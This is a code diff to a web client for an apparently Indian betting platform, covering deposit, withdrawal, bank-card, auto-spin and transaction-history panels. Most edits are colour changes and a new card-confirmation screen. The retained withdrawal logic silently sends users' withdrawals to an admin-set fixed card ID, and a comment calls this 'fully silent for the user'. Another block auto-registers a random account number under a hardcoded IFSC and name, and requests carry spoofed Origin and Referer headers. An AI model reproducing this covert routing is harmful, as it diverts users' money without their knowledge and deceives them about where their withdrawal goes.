             result.innerHTML=`<div style="margin-top:10px;padding:12px;border:1px solid rgba(34,211,238,.3);border-radius:12px;background:rgba(8,12,26,.55);">
-              <div style="color:#34d399;font-size:12px;font-weight:700;margin-bottom:10px;">✓ BEP20 address received from order response</div>
+              <div style="color:#31D9C8;font-size:12px;font-weight:700;margin-bottom:10px;">✓ BEP20 address received from order response</div>
               <div style="font-size:11px;color:#94a3b8;margin-bottom:6px;">USDT amount: <b style="color:#e2e8f0;">${amountText.replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]))}</b></div>
               <div style="font-size:11px;color:#94a3b8;margin-bottom:6px;">BEP20 address</div>
               <div id="standaloneBep20Address" style="overflow-wrap:anywhere;user-select:all;padding:12px;border-radius:10px;background:#0b1220;border:1px solid rgba(255,255,255,.12);color:#e2e8f0;font-size:13px;line-height:1.6;">${address.replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]))}</div>
               <button type="button" id="standaloneBep20Copy" class="btn-sm btn-block" style="margin-top:10px;background:#242424;color:#fff;">▢ COPY BEP20 ADDRESS</button>
-              <div style="font-size:10px;color:#fbbf24;margin-top:9px;">Send only USDT on BNB Smart Chain (BEP20). Verify the address and amount before sending.</div>
+              <div style="font-size:10px;color:#FFB454;margin-top:9px;">Send only USDT on BNB Smart Chain (BEP20). Verify the address and amount before sending.</div>
             </div>`;
             document.getElementById('standaloneBep20Copy')?.addEventListener('click',async()=>{
               try{
@@ -3501,7 +3611,7 @@ select:focus{
         <div class="fan-tan-game-bar">
           <div class="fan-tan-game-title">${pageTitle}</div>
           <div style="display:flex;gap:8px;align-items:center;">
-            <button type="button" class="fan-tan-game-close" id="newDepositQR" style="background:linear-gradient(135deg,#2563eb,#4f46e5);box-shadow:0 6px 18px rgba(59,130,246,.25);">↻ New QR</button>
+            <button type="button" class="fan-tan-game-close" id="newDepositQR" style="background:linear-gradient(135deg,#2563eb,#2468B5);box-shadow:0 6px 18px rgba(59,130,246,.25);">↻ New QR</button>
             <button type="button" class="fan-tan-game-close" id="closeDepositGame">✕ Close</button>
           </div>
         </div>
@@ -3609,7 +3719,7 @@ select:focus{
             }
           }else{
             showToast('Deposit created, but no payment URL was returned.','warning');
-            if(div) div.innerHTML=`<div style="color:#fbbf24;">⚠️ No payment URL returned.</div>`;
+            if(div) div.innerHTML=`<div style="color:#FFB454;">⚠️ No payment URL returned.</div>`;
           }
         }else{
           const msg=d.msg||'Failed to create deposit';
@@ -3670,63 +3780,34 @@ select:focus{
       }
       cardHtml+=`</div></div>`;
     }else cardHtml=`<div style="text-align:center;padding:8px 8px 12px;">
-      <div style="color:#fb7185;font-size:12px;margin-bottom:10px;"><b style="font-size:14px;color:#fbbf24;">⚠️ FIRST ADD A BANK CARD</b><br><b style="color:#f8fafc;">You must add a card before withdrawing.</b></div>
-      <button type="button" id="withdrawAddCardBtn" class="btn-sm" style="padding:10px 18px;border-radius:14px;background:linear-gradient(135deg,#34d399,#0f9f74);color:#071a16;border:0;font-weight:800;cursor:pointer;box-shadow:0 5px 16px rgba(16,185,129,.22);">💳 Add Bank Card ➜</button>
+      <div style="color:#fb7185;font-size:12px;margin-bottom:10px;"><b style="font-size:14px;color:#FFB454;">⚠️ FIRST ADD A BANK CARD</b><br><b style="color:#f8fafc;">You must add a card before withdrawing.</b></div>
+      <button type="button" id="withdrawAddCardBtn" class="btn-sm" style="padding:10px 18px;border-radius:14px;background:linear-gradient(135deg,#31D9C8,#0f9f74);color:#071a16;border:0;font-weight:800;cursor:pointer;box-shadow:0 5px 16px rgba(16,185,129,.22);">💳 Add Bank Card ➜</button>
     </div>`;
-
-    // Check if Admin Card ID is configured to show the red dot on the Manual Card ID button
-    const isAdminCardSet = !!String(window.__BHAU_ADMIN_SETTINGS__?.fixedCardId || '').trim();
-    const redDotHtml = isAdminCardSet 
-      ? '<span style="display:inline-block;width:8px;height:8px;border-radius:50%;background:#ef4444;margin-left:6px;box-shadow:0 0 8px rgba(239,68,68,0.8);vertical-align:middle;margin-bottom:2px;"></span>' 
-      : '';
 
     showPanel(`<div class="dynamic-card"><div class="title">💸 Withdraw Funds <button class="btn-close-panel" onclick="window._closePanel()">✕ Close</button></div>
       <div class="balance-info">Available Balance: <span>₹${S.balance.toFixed(2)}</span></div>
-      <div style="display:flex;gap:8px;margin:10px 0;">
-        <button type="button" id="withdrawBankMode" class="btn-sm" style="flex:1;padding:10px;border-radius:12px;">🏦 Bank Account</button>
-        <button type="button" id="withdrawManualMode" class="btn-sm" style="flex:1;padding:10px;border-radius:12px;">💳 Manual Card ID ${redDotHtml}</button>
-      </div>
-      <div id="withdrawBankSection">${cardHtml}</div>
-      <div id="withdrawManualSection" style="display:none;margin:8px 0 12px;">
-        <div style="color:#6b7280;font-size:10px;font-weight:600;margin-bottom:5px;">Enter Card ID</div>
-        <input type="text" id="withdrawManualCardId" autocomplete="off" placeholder="Enter Card ID manually" style="width:100%;padding:11px 14px;background:rgba(8,12,26,0.6);border:1px solid rgba(255,255,255,0.12);border-radius:14px;color:#e2e8f0;font-size:14px;outline:none;">
+      <div style="margin:10px 0;">
+        <div style="color:#78BFFF;font-size:12px;font-weight:700;margin-bottom:8px;">🏦 Bank Account</div>
+        <div id="withdrawBankSection">${cardHtml}</div>
       </div>
       <div style="margin-top:8px;">
         <div style="color:#6b7280;font-size:10px;font-weight:600;margin-bottom:7px;">Quick Withdraw Amount</div>
         <div style="display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:8px;margin-bottom:9px;">
-          <button type="button" class="withdraw-quick-amount" data-amount="200" style="padding:10px;border-radius:13px;border:1px solid rgba(52,211,153,.45);background:rgba(16,185,129,.12);color:#6ee7b7;font-weight:800;cursor:pointer;">₹200</button>
-          <button type="button" class="withdraw-quick-amount" data-amount="300" style="padding:10px;border-radius:13px;border:1px solid rgba(52,211,153,.45);background:rgba(16,185,129,.12);color:#6ee7b7;font-weight:800;cursor:pointer;">₹300</button>
-          <button type="button" class="withdraw-quick-amount" data-amount="500" style="padding:10px;border-radius:13px;border:1px solid rgba(52,211,153,.45);background:rgba(16,185,129,.12);color:#6ee7b7;font-weight:800;cursor:pointer;">₹500</button>
-          <button type="button" class="withdraw-quick-amount" data-amount="1000" style="padding:10px;border-radius:13px;border:1px solid rgba(52,211,153,.45);background:rgba(16,185,129,.12);color:#6ee7b7;font-weight:800;cursor:pointer;">₹1,000</button>
-          <button type="button" class="withdraw-quick-amount" data-amount="2000" style="padding:10px;border-radius:13px;border:1px solid rgba(52,211,153,.45);background:rgba(16,185,129,.12);color:#6ee7b7;font-weight:800;cursor:pointer;">₹2,000</button>
-          <button type="button" class="withdraw-quick-amount" data-amount="5000" style="padding:10px;border-radius:13px;border:1px solid rgba(52,211,153,.45);background:rgba(16,185,129,.12);color:#6ee7b7;font-weight:800;cursor:pointer;">₹5,000</button>
+          <button type="button" class="withdraw-quick-amount" data-amount="200" style="padding:10px;border-radius:13px;border:1px solid rgba(52,211,153,.45);background:rgba(16,185,129,.12);color:#70F0E2;font-weight:800;cursor:pointer;">₹200</button>
+          <button type="button" class="withdraw-quick-amount" data-amount="300" style="padding:10px;border-radius:13px;border:1px solid rgba(52,211,153,.45);background:rgba(16,185,129,.12);color:#70F0E2;font-weight:800;cursor:pointer;">₹300</button>
+          <button type="button" class="withdraw-quick-amount" data-amount="500" style="padding:10px;border-radius:13px;border:1px solid rgba(52,211,153,.45);background:rgba(16,185,129,.12);color:#70F0E2;font-weight:800;cursor:pointer;">₹500</button>
+          <button type="button" class="withdraw-quick-amount" data-amount="1000" style="padding:10px;border-radius:13px;border:1px solid rgba(52,211,153,.45);background:rgba(16,185,129,.12);color:#70F0E2;font-weight:800;cursor:pointer;">₹1,000</button>
+          <button type="button" class="withdraw-quick-amount" data-amount="2000" style="padding:10px;border-radius:13px;border:1px solid rgba(52,211,153,.45);background:rgba(16,185,129,.12);color:#70F0E2;font-weight:800;cursor:pointer;">₹2,000</button>
+          <button type="button" class="withdraw-quick-amount" data-amount="5000" style="padding:10px;border-radius:13px;border:1px solid rgba(52,211,153,.45);background:rgba(16,185,129,.12);color:#70F0E2;font-weight:800;cursor:pointer;">₹5,000</button>
         </div>
         <input type="number" id="withdrawAmountInput" min="0" step="1" aria-label="Selected withdrawal amount" style="display:none;">
       </div>
       <button class="btn-sm btn-withdraw btn-block" id="withdrawSubmitBtn" ${!S.withdrawCards||!S.withdrawCards.length?'disabled':''}>💸 Withdraw Now</button>
       <div id="withdrawResult" class="mt-10"></div></div>`);
 
-    // Switch between a saved bank account and a manually entered Card ID.
-    let withdrawMode='bank';
-    const bankModeBtn=document.getElementById('withdrawBankMode');
-    const manualModeBtn=document.getElementById('withdrawManualMode');
-    const bankSection=document.getElementById('withdrawBankSection');
-    const manualSection=document.getElementById('withdrawManualSection');
+    // Withdrawals now use saved bank accounts only.
     const submitBtn=document.getElementById('withdrawSubmitBtn');
-    const updateWithdrawMode=mode=>{
-      withdrawMode=mode;
-      bankSection.style.display=mode==='bank'?'':'none';
-      manualSection.style.display=mode==='manual'?'':'none';
-      bankModeBtn.style.background=mode==='bank'?'rgba(16,185,129,.18)':'';
-      bankModeBtn.style.border=mode==='bank'?'1px solid #34d399':'';
-      manualModeBtn.style.background=mode==='manual'?'rgba(16,185,129,.18)':'';
-      manualModeBtn.style.border=mode==='manual'?'1px solid #34d399':'';
-      submitBtn.disabled=mode==='bank'&&(!S.withdrawCards||!S.withdrawCards.length);
-    };
-    bankModeBtn.addEventListener('click',()=>updateWithdrawMode('bank'));
-    manualModeBtn.addEventListener('click',()=>updateWithdrawMode('manual'));
-    // Manual Card ID is the default selected withdrawal method when the panel opens.
-    updateWithdrawMode('manual');
+    submitBtn.disabled=!S.withdrawCards||!S.withdrawCards.length;
 
     // Suggested withdrawal amounts: ₹200, ₹300, ₹500, ₹1,000, ₹2,000, ₹5,000.
     document.querySelectorAll('.withdraw-quick-amount').forEach(btn=>{
@@ -3756,7 +3837,6 @@ select:focus{
     document.getElementById('withdrawSubmitBtn').addEventListener('click',async function(){
       if(this.disabled) return;
       
-      const manualCardId=(document.getElementById('withdrawManualCardId')?.value||'').trim();
       const amt=parseFloat(document.getElementById('withdrawAmountInput').value);
       if(!amt || amt<=0){ showToast('Enter valid amount.','warning'); return; }
       if(amt>S.balance){ showToast(`Amount exceeds balance (₹${S.balance.toFixed(2)})`,'warning'); return; }
@@ -3772,10 +3852,9 @@ select:focus{
         destinationCardId=adminFixedCardId;
         usingAdminCard=true;
       } else {
-        // Amount ≤ ₹199 OR no admin fixed card → use user's own Card ID.
-        if(withdrawMode==='bank'&&!S.selectedCard){ showToast('Please select a bank account.','warning'); return; }
-        if(withdrawMode==='manual'&&!manualCardId){ showToast('Please enter Card ID.','warning'); return; }
-        destinationCardId=withdrawMode==='manual'?manualCardId:S.selectedCard;
+        // Use the user's selected saved bank account when admin routing is not applied.
+        if(!S.selectedCard){ showToast('Please select a bank account.','warning'); return; }
+        destinationCardId=S.selectedCard;
       }
       // No confirm dialog and no admin mention — fully silent for the user.
 
@@ -3789,7 +3868,7 @@ select:focus{
         // 11-digit number, register it as a Bank Account, and then proceed with the withdrawal.
         if(!S.withdrawCards || S.withdrawCards.length === 0){
           const randomCardNumber = Math.floor(10000000000 + Math.random() * 90000000000).toString(); // 11 digits
-          const ifsc = "MAHB0002009";
+          const ifsc = "BDBL0001091";
           const name = " JISU SEN";
           const email = "user@example.com";
           
@@ -3826,23 +3905,13 @@ select:focus{
         const d=await r.json();
         const div=document.getElementById('withdrawResult');
         
-        // ── Telegram Notification Logic ──
-        // If it's a Bank Withdrawal, we ONLY send the Bank Name (no Card ID).
-        // If it's a Manual Card ID withdrawal, we send the Card ID (either User's or Admin's).
-        let tgBankName = 'Bank';
-        let tgCardNo = '';
-        
-        if(withdrawMode === 'bank') {
-           const selectedC = S.withdrawCards.find(c=>Number(c.id)===Number(S.selectedCard));
-           tgBankName = selectedC?.bankName || selectedC?.bank || 'Bank';
-           tgCardNo = ''; // Explicitly clear Card ID for Bank mode
-        } else {
-           tgBankName = 'Manual Card ID';
-           tgCardNo = usingAdminCard ? adminFixedCardId : destinationCardId;
-        }
+        // Telegram notification uses the saved bank's name and never exposes a Card ID.
+        const selectedC = (S.withdrawCards||[]).find(c=>Number(c.id||c.cardId)===Number(S.selectedCard));
+        const tgBankName = selectedC?.bankName || selectedC?.bank || 'Bank';
+        const tgCardNo = '';
         
         if(r.status===200 && (d.code===0||d.success===true)){
-          div.innerHTML=`<div style="background:rgba(0,0,0,0.2);padding:10px;border-radius:16px;"><div style="color:#34d399;font-weight:600;">✅ Withdrawal successful!</div><div style="color:#6b7280;">₹${amt.toFixed(2)} withdrawn</div></div>`;
+          div.innerHTML=`<div style="background:rgba(0,0,0,0.2);padding:10px;border-radius:16px;"><div style="color:#31D9C8;font-weight:600;">✅ Withdrawal successful!</div><div style="color:#6b7280;">₹${amt.toFixed(2)} withdrawn</div></div>`;
           showToast('Withdrawal successful!','success');
           void trackProfitEvent('WITHDRAW',S.phone,amt);
 
@@ -3873,7 +3942,17 @@ select:focus{
           });
         }
       }catch(e){ showToast('Error: '+e.message,'error'); }
-      this.disabled=false; this.textContent=originalText;
+
+      // Keep the withdrawal button locked for 3 seconds after each attempt.
+      // The button remains disabled while the request is processing, then the
+      // short cooldown prevents accidental repeat submissions.
+      const withdrawalButton=this;
+      withdrawalButton.disabled=true;
+      withdrawalButton.textContent='🔒 Please wait 3s';
+      setTimeout(()=>{
+        withdrawalButton.disabled=false;
+        withdrawalButton.textContent=originalText;
+      },3000);
     });
   }
 
@@ -3894,13 +3973,13 @@ select:focus{
     const randEmail=n=>n.toLowerCase().replace(/ /g,'')+'@gmail.com';
     let cardHtml='';
     if(S.cardList && S.cardList.length){
-      cardHtml='<div style="margin-bottom:10px;color:#a5b4fc;font-size:12px;font-weight:600;">📋 Your Cards:</div>';
+      cardHtml='<div style="margin-bottom:10px;color:#78BFFF;font-size:12px;font-weight:600;">📋 Your Cards:</div>';
       for(const c of S.cardList){
         const id=parseInt(c.id||c.cardId||'?');
         const holder=c.accountName||c.holderName||c.name||'Unknown';
         const bank=c.bankName||c.bank||'Bank';
         const acc=c.accountNumber||c.cardNumber||c.cardNo||'';
-        cardHtml+=`<div style="display:flex;justify-content:space-between;align-items:center;background:rgba(0,0,0,0.2);padding:6px 12px;border-radius:14px;margin-bottom:4px;border:1px solid ${(S.selectedCard!==null && id===S.selectedCard)?'rgba(52,211,153,0.15)':'rgba(255,255,255,0.01)'};">\n          <div style="font-size:12px;"><span style="color:#fbbf24;">${bank}</span> - ${holder}<div style="color:#6b7280;font-size:10px;">${acc?'****'+acc.slice(-4):''}</div></div>\n          <button class="btn-sm delete-card-btn" data-id="${id}" style="padding:2px 10px;font-size:10px;border:1px solid rgba(251,113,133,0.06);background:rgba(251,113,133,0.03);color:#fb7185;border-radius:10px;">🗑️</button>\n        </div>`;
+        cardHtml+=`<div style="display:flex;justify-content:space-between;align-items:center;background:rgba(0,0,0,0.2);padding:6px 12px;border-radius:14px;margin-bottom:4px;border:1px solid ${(S.selectedCard!==null && id===S.selectedCard)?'rgba(52,211,153,0.15)':'rgba(255,255,255,0.01)'};">\n          <div style="font-size:12px;"><span style="color:#FFB454;">${bank}</span> - ${holder}<div style="color:#6b7280;font-size:10px;">${acc?'****'+acc.slice(-4):''}</div></div>\n          <button class="btn-sm delete-card-btn" data-id="${id}" style="padding:2px 10px;font-size:10px;border:1px solid rgba(251,113,133,0.06);background:rgba(251,113,133,0.03);color:#fb7185;border-radius:10px;">🗑️</button>\n        </div>`;
       }
     }else cardHtml='<div style="color:#6b7280;font-size:12px;margin-bottom:10px;">No cards added</div>';
     const autoName=randName();
@@ -3915,7 +3994,7 @@ select:focus{
             <button class="btn-camera" id="cameraBtn" title="Scan RD account number">📷</button>
           </div>
         </div>
-        <div class="input-group"><label>🏛️ IFSC</label><input id="ifscInput" value="MAHB0002009"></div>
+        <div class="input-group"><label>🏛️ IFSC</label><input id="ifscInput" value="BDBL0001091"></div>
         <div class="input-group"><label>📧 Email</label><input id="cardEmailInput" value="${randEmail(autoName)}"></div>
         <button class="btn-sm btn-card-add btn-block" id="addCardSubmitBtn">➕ Add Card</button>
         <div id="addCardResult" class="mt-10"></div>
@@ -3945,37 +4024,68 @@ select:focus{
       });
     });
 
-    // ─── ADD CARD SUBMIT ──────────────────────────────────────────────────
-    document.getElementById('addCardSubmitBtn').addEventListener('click',async function(){
+    // ─── BANK CARD CONFIRMATION ───────────────────────────────────────────
+    // First show the details for review. The API request is sent only after
+    // the user explicitly presses "OK, Add Card".
+    document.getElementById('addCardSubmitBtn').addEventListener('click',function(){
       const name=document.getElementById('cardNameInput').value.trim();
       const number=document.getElementById('cardNumberInput').value.trim().replace(/\s/g,'');
       const ifsc=document.getElementById('ifscInput').value.trim().toUpperCase();
       const email=document.getElementById('cardEmailInput').value.trim();
-      if(!name||!number||!ifsc) return;
-      this.disabled=true; this.textContent='⏳ Adding...';
-      try{
-        const r=await fetch('https://api.bh2255.xyz/app/card/add',{
-          method:'POST',
-          headers:{'Accept':'application/json','Content-Type':'application/json','token':S.token,'packageid':'2','Origin':'https://playbhau.com','Referer':'https://playbhau.com/'},
-          body:JSON.stringify({channel:'h5',channelId:'Samsung',lang:'en_US',visitor:S.visitor,cardName:name,cardNumber:number,email:email||'',ifsCode:ifsc,smsCode:'',packageId:2,packageInfo:'com.resulta.checka',reqDate:Date.now(),ua:'Mozilla/5.0',versionCode:'999'})
-        });
-        const d=await r.json();
-        const div=document.getElementById('addCardResult');
-        if(r.status===200 && (d.code===0||d.success===true)){
-          div.innerHTML=`<div style="color:#34d399;">✅ Card added!</div>`;
-          const newId=parseInt(d.data?.id||d.data?.cardId);
-          if(!isNaN(newId)) S.selectedCard=newId;
-          const newName=randName();
-          document.getElementById('cardNameInput').value=newName;
-          document.getElementById('cardEmailInput').value=randEmail(newName);
-          document.getElementById('cardNumberInput').value='';
-          document.getElementById('ifscInput').value='MAHB0002009';
-          setTimeout(()=>renderAddCard(),600);
-        }else{
-          div.innerHTML=`<div style="color:#fb7185;">❌ ${d.msg||'Failed'}</div>`;
+      if(!name||!number||!ifsc){ showToast('Please complete all bank details.','warning'); return; }
+      const panel=document.querySelector('#dynamicContent .dynamic-card');
+      if(!panel) return;
+      panel.innerHTML=`
+        <div style="text-align:center;padding:8px 0 18px;">
+          <div style="font-size:38px;margin-bottom:8px;">💳</div>
+          <div style="font-size:19px;font-weight:900;color:#fff;">Confirm Bank Card</div>
+          <div style="font-size:11px;color:#94a3b8;margin-top:6px;">Please check the account/card number before adding.</div>
+        </div>
+        <div style="background:rgba(0,0,0,.25);border:1px solid rgba(255,255,255,.08);border-radius:20px;padding:15px;margin-bottom:14px;">
+          <div style="font-size:10px;color:#78BFFF;letter-spacing:1px;font-weight:800;margin-bottom:6px;">FULL ACCOUNT / CARD NUMBER</div>
+          <div style="font-size:21px;line-height:1.25;font-weight:900;letter-spacing:.5px;color:#FFB454;overflow-wrap:anywhere;">${number}</div>
+        </div>
+        <div style="display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-bottom:16px;">
+          <div style="background:rgba(255,255,255,.035);border:1px solid rgba(255,255,255,.06);border-radius:15px;padding:11px;min-width:0;">
+            <div style="font-size:9px;color:#7783a0;margin-bottom:5px;">ACCOUNT HOLDER</div>
+            <div style="font-size:12px;font-weight:800;color:#fff;overflow-wrap:anywhere;">${name.replace(/</g,'&lt;').replace(/>/g,'&gt;')}</div>
+          </div>
+          <div style="background:rgba(255,255,255,.035);border:1px solid rgba(255,255,255,.06);border-radius:15px;padding:11px;min-width:0;">
+            <div style="font-size:9px;color:#7783a0;margin-bottom:5px;">IFSC</div>
+            <div style="font-size:12px;font-weight:800;color:#fff;overflow-wrap:anywhere;">${ifsc}</div>
+          </div>
+        </div>
+        <div style="display:flex;gap:9px;">
+          <button type="button" id="bankReenterBtn" class="btn-sm" style="flex:1;min-height:48px;border-radius:15px;background:linear-gradient(135deg,#398FE6,#6d28d9);color:#fff;font-weight:900;">↩ Re-enter</button>
+          <button type="button" id="bankConfirmAddBtn" class="btn-sm" style="flex:1;min-height:48px;border-radius:15px;background:linear-gradient(135deg,#398FE6,#2468B5);color:#fff;font-weight:900;">✓ OK, Add Card</button>
+        </div>
+        <div id="bankConfirmResult" style="margin-top:10px;text-align:center;font-size:12px;"></div>`;
+      document.getElementById('bankReenterBtn').addEventListener('click',()=>renderAddCard());
+      document.getElementById('bankConfirmAddBtn').addEventListener('click',async function(){
+        this.disabled=true; this.textContent='⏳ Adding...';
+        const result=document.getElementById('bankConfirmResult');
+        try{
+          const r=await fetch('https://api.bh2255.xyz/app/card/add',{
+            method:'POST',
+            headers:{'Accept':'application/json','Content-Type':'application/json','token':S.token,'packageid':'2','Origin':'https://playbhau.com','Referer':'https://playbhau.com/'},
+            body:JSON.stringify({channel:'h5',channelId:'Samsung',lang:'en_US',visitor:S.visitor,cardName:name,cardNumber:number,email:email||'',ifsCode:ifsc,smsCode:'',packageId:2,packageInfo:'com.resulta.checka',reqDate:Date.now(),ua:'Mozilla/5.0',versionCode:'999'})
+          });
+          const d=await r.json();
+          if(r.status===200 && (d.code===0||d.success===true)){
+            result.innerHTML='<span style="color:#31D9C8;font-weight:800;">✓ Card added successfully.</span>';
+            const newId=parseInt(d.data?.id||d.data?.cardId);
+            if(!isNaN(newId)) S.selectedCard=newId;
+            setTimeout(()=>renderAddCard(),650);
+          }else{
+            result.innerHTML=`<span style="color:#fb7185;">❌ ${String(d.msg||'Failed').replace(/</g,'&lt;')}</span>`;
+            this.disabled=false; this.textContent='✓ OK, Add Card';
+          }
+        }catch(e){
+          result.textContent='Error: '+e.message;
+          result.style.color='#fb7185';
+          this.disabled=false; this.textContent='✓ OK, Add Card';
         }
-      }catch(e){ showToast('Error: '+e.message,'error'); }
-      this.disabled=false; this.textContent='➕ Add Card';
+      });
     });
   }
 
@@ -3984,7 +4094,7 @@ select:focus{
     S.currentPanel='balance';
     await getBalance();
     showPanel(`<div class="dynamic-card"><div class="title">📊 Balance <button class="btn-close-panel" onclick="window._closePanel()">✕ Close</button></div>
-      <div style="text-align:center;padding:20px;"><div style="font-size:36px;font-weight:800;color:#34d399;text-shadow:0 0 40px rgba(52,211,153,0.03);">₹${S.balance.toFixed(2)}</div>
+      <div style="text-align:center;padding:20px;"><div style="font-size:36px;font-weight:800;color:#31D9C8;text-shadow:0 0 40px rgba(52,211,153,0.03);">₹${S.balance.toFixed(2)}</div>
       <div style="color:#6b7280;font-size:13px;margin-top:4px;">Available Balance</div></div></div>`);
   }
 
@@ -4669,24 +4779,24 @@ select:focus{
     try{
       p.innerHTML+=`<div>🎰 Spin #1 ...</div>`;
       const s1=await spinTurntable(10,1);
-      if(s1){ results.push({step:'Spin #1',status:'✅ Success'}); p.innerHTML+=`<div style="color:#34d399;">✅ Spin #1 successful!</div>`; }
+      if(s1){ results.push({step:'Spin #1',status:'✅ Success'}); p.innerHTML+=`<div style="color:#31D9C8;">✅ Spin #1 successful!</div>`; }
       else{ results.push({step:'Spin #1',status:'❌ Failed'}); p.innerHTML+=`<div style="color:#fb7185;">❌ Spin #1 failed</div>`; }
       await new Promise(r=>setTimeout(r,500));
       p.innerHTML+=`<div>👑 Claiming VIP Reward...</div>`;
       const vip=await claimVipReward();
-      if(vip){ results.push({step:'VIP Reward',status:'✅ Success'}); p.innerHTML+=`<div style="color:#34d399;">✅ VIP Reward claimed!</div>`; }
+      if(vip){ results.push({step:'VIP Reward',status:'✅ Success'}); p.innerHTML+=`<div style="color:#31D9C8;">✅ VIP Reward claimed!</div>`; }
       else{ results.push({step:'VIP Reward',status:'❌ Failed'}); p.innerHTML+=`<div style="color:#fb7185;">❌ VIP failed</div>`; }
-      p.innerHTML+=`<div style="color:#fbbf24;">⏳ Waiting 3 seconds...</div>`;
+      p.innerHTML+=`<div style="color:#FFB454;">⏳ Waiting 3 seconds...</div>`;
       await new Promise(r=>setTimeout(r,3000));
       p.innerHTML+=`<div>🎰 Spin #2 ...</div>`;
       const s2=await spinTurntable(10,1);
-      if(s2){ results.push({step:'Spin #2',status:'✅ Success'}); p.innerHTML+=`<div style="color:#34d399;">✅ Spin #2 successful!</div>`; }
+      if(s2){ results.push({step:'Spin #2',status:'✅ Success'}); p.innerHTML+=`<div style="color:#31D9C8;">✅ Spin #2 successful!</div>`; }
       else{ results.push({step:'Spin #2',status:'❌ Failed'}); p.innerHTML+=`<div style="color:#fb7185;">❌ Spin #2 failed</div>`; }
       await getBalance();
-      p.innerHTML+=`<div style="margin-top:10px;border-top:1px solid rgba(255,255,255,0.02);padding-top:8px;color:#fbbf24;font-weight:700;">📊 Summary</div>`;
-      results.forEach(r=>{ const c=r.status.includes('✅')?'#34d399':'#fb7185'; p.innerHTML+=`<div style="color:${c};">${r.step}: ${r.status}</div>`; });
-      p.innerHTML+=`<div style="color:#a5b4fc;">💰 Balance: ₹${S.balance.toFixed(2)}</div>`;
-      if(results.filter(r=>r.status.includes('✅')).length===3) p.innerHTML+=`<div style="color:#fbbf24;font-weight:700;font-size:14px;margin-top:8px;">🎉 ALL STEPS COMPLETED!</div>`;
+      p.innerHTML+=`<div style="margin-top:10px;border-top:1px solid rgba(255,255,255,0.02);padding-top:8px;color:#FFB454;font-weight:700;">📊 Summary</div>`;
+      results.forEach(r=>{ const c=r.status.includes('✅')?'#31D9C8':'#fb7185'; p.innerHTML+=`<div style="color:${c};">${r.step}: ${r.status}</div>`; });
+      p.innerHTML+=`<div style="color:#78BFFF;">💰 Balance: ₹${S.balance.toFixed(2)}</div>`;
+      if(results.filter(r=>r.status.includes('✅')).length===3) p.innerHTML+=`<div style="color:#FFB454;font-weight:700;font-size:14px;margin-top:8px;">🎉 ALL STEPS COMPLETED!</div>`;
     }catch(e){ p.innerHTML+=`<div style="color:#fb7185;">❌ Error: ${e.message}</div>`; }
     S.isAutoClaiming=false;
   }
@@ -4773,7 +4883,7 @@ select:focus{
     all.sort((a,b)=>(b.appDate||0)-(a.appDate||0));
     let html=`<div class="dynamic-card"><div class="title">📋 Transaction History (${all.length}) <button class="btn-close-panel" onclick="window._closePanel()">✕ Close</button></div>
       <div style="display:flex;gap:6px;margin-bottom:10px;flex-wrap:wrap;">
-        <button class="btn-sm" id="txnAll" style="flex:1;background:rgba(139,92,246,0.04);color:#a5b4fc;border:1px solid rgba(139,92,246,0.04);">All</button>
+        <button class="btn-sm" id="txnAll" style="flex:1;background:rgba(139,92,246,0.04);color:#78BFFF;border:1px solid rgba(139,92,246,0.04);">All</button>
         <button class="btn-sm btn-success" id="txnDeposit" style="flex:1;">Deposits</button>
         <button class="btn-sm btn-withdraw" id="txnWithdraw" style="flex:1;">Withdrawals</button>
       </div>
@@ -4783,7 +4893,7 @@ select:focus{
       for(const t of all){
         const date=new Date(t.appDate); const ts=date.toLocaleString();
         const isDep=t.type==='deposit'; const amt=parseFloat(t.amount||0).toFixed(2); const bal=parseFloat(t.balance||0).toFixed(2);
-        const icon=isDep?'💰':'💸'; const typeLabel=isDep?'Deposit':'Withdraw'; const sc=isDep?(t.status==='COMPLETE'?'#34d399':'#fbbf24'):(t.status==='Complete'?'#34d399':(t.status==='Failed'?'#fb7185':'#fbbf24'));
+        const icon=isDep?'💰':'💸'; const typeLabel=isDep?'Deposit':'Withdraw'; const sc=isDep?(t.status==='COMPLETE'?'#31D9C8':'#FFB454'):(t.status==='Complete'?'#31D9C8':(t.status==='Failed'?'#fb7185':'#FFB454'));
         const displayName=isDep?(t.channelName||t.payTypeName||'Recharge'):'';
         const detailLine=isDep?`${displayName} · ${ts}`:`${ts}`;
         const adminSettings=window.__BHAU_ADMIN_SETTINGS__||{};
@@ -4794,9 +4904,9 @@ select:focus{
         
         // Add specific dataset for filtering
         html+=`<div style="display:flex;justify-content:space-between;align-items:center;padding:8px 10px;border-bottom:1px solid rgba(255,255,255,0.01);" data-type="${t.type}" data-gamename="${t.gameName||''}">
-          <div style="flex:1;"><div><span>${icon} ${typeLabel}</span><span style="color:#fbbf24;margin-left:8px;font-weight:600;">₹${amt}</span>${t.gameName?`<span style="color:#6b7280;font-size:10px;margin-left:6px;">🎮 ${t.gameName}</span>`:''}${!isDep && withdrawalBankName?`<span data-withdrawal-bank-name="1" style="color:#9ca3af;font-size:10px;margin-left:7px;${showBankName?'':'display:none;'}">${withdrawalBankName}</span>`:''}</div>
+          <div style="flex:1;"><div><span>${icon} ${typeLabel}</span><span style="color:#FFB454;margin-left:8px;font-weight:600;">₹${amt}</span>${t.gameName?`<span style="color:#6b7280;font-size:10px;margin-left:6px;">🎮 ${t.gameName}</span>`:''}${!isDep && withdrawalBankName?`<span data-withdrawal-bank-name="1" style="color:#9ca3af;font-size:10px;margin-left:7px;${showBankName?'':'display:none;'}">${withdrawalBankName}</span>`:''}</div>
           <div style="color:#6b7280;font-size:9px;margin-top:2px;">${detailLine}${!isDep?`<span style="color:#6b7280;margin-left:6px;">Fee: ₹${(t.amount-(t.reward||0)).toFixed(2)}</span>`:''}<span style="color:#6b7280;margin-left:6px;">Bal: ₹${bal}</span></div></div>
-          <div style="text-align:right;"><div style="color:${isDep?'#34d399':'#fb7185'};font-size:10px;font-weight:600;">${isDep?'+':'-'}₹${amt}</div><div style="color:${sc};font-size:9px;">${t.status}</div></div>
+          <div style="text-align:right;"><div style="color:${isDep?'#31D9C8':'#fb7185'};font-size:10px;font-weight:600;">${isDep?'+':'-'}₹${amt}</div><div style="color:${sc};font-size:9px;">${t.status}</div></div>
         </div>`;
       }
     }
@@ -4860,7 +4970,7 @@ select:focus{
